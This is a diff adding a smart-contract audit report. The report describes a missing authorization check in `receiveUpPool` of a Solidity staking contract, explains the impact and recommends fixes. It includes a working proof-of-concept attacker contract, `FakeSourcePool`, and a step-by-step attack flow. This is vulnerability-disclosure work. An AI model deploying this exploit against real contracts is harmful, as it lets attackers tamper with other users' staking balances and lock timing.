@@ -1,0 +1,76 @@
+I reviewed the custom contracts in scope (`LaunchpadLockableStaking`, `StandaloneTreasury`, `AdminableUpgradeable`) and found **one concrete access-control issue**.
+
+---
+
+### 1) `receiveUpPool` — missing caller authorization  
+**File:** `contracts/staking/LaunchpadLockableStaking.sol`  
+**Function:** `receiveUpPool(address account, uint256 amount)`  
+**Lines:** ~`404-439` (function block)
+
+#### Why this is an access control issue
+`receiveUpPool` is meant to “accept up-pool requests from another pool”, but it is declared `external` **without any modifier** (no `onlyOwner`, no `onlyOwnerOrAdmin`, no whitelist of trusted pools).
+
+So **any external caller** can invoke it and mutate arbitrary user state:
+- `updateDepositLockStart(account, newLockStartTime);`
+- `userInfo[account].amount += amount;`
+- `lastClaimedAt[account] = block.timestamp;`
+
+Additionally, it calls `LaunchpadLockableStaking(msg.sender).isLocked(account)` and `.depositLockStart(account)` when recipient is not currently locked, meaning the contract trusts unverified `msg.sender` to provide lock metadata.
+
+#### Impact
+An attacker can:
+- bypass normal `deposit()` controls (including `halted` check and deposit-fee path),
+- force updates to another user’s lock/reward timing (griefing),
+- inject staking amount for arbitrary users via unauthorized entrypoint,
+- manipulate lock start by using a malicious caller contract that returns crafted `isLocked/depositLockStart`.
+
+---
+
+## Proof of Concept (PoC)
+
+```solidity
+contract FakeSourcePool {
+    IERC20Upgradeable public token;
+    LaunchpadLockableStaking public target;
+
+    constructor(address _token, address _target) {
+        token = IERC20Upgradeable(_token);
+        target = LaunchpadLockableStaking(_target);
+    }
+
+    // attacker-controlled lock metadata
+    function isLocked(address) external pure returns (bool) { 
+        return true; 
+    }
+
+    function depositLockStart(address) external pure returns (uint256) { 
+        return 0; // crafted old timestamp / unlocked outcome in target
+    }
+
+    function attack(address beneficiary, uint256 amount) external {
+        // Fund this contract with staking token beforehand
+        token.approve(address(target), amount);
+
+        // No auth check in target => succeeds
+        target.receiveUpPool(beneficiary, amount);
+    }
+}
+```
+
+### Attack flow
+1. Attacker deploys `FakeSourcePool`.
+2. Attacker funds it with staking tokens.
+3. Calls `FakeSourcePool.attack(victimOrSelf, amount)`.
+4. `target.receiveUpPool(...)` executes successfully even though caller is not a trusted pool.
+
+This confirms unauthorized access to privileged migration-like state transition logic.
+
+---
+
+## Recommendation
+Restrict `receiveUpPool` to trusted pool senders, e.g.:
+- `require(msg.sender` is in approved pool list), or
+- dedicated role (`onlyRole(POOL_ROLE)`), or
+- `require(msg.sender == expectedPool)` depending on architecture.
+
+Also avoid trusting arbitrary `msg.sender` for lock metadata; use internal state or trusted contracts only.
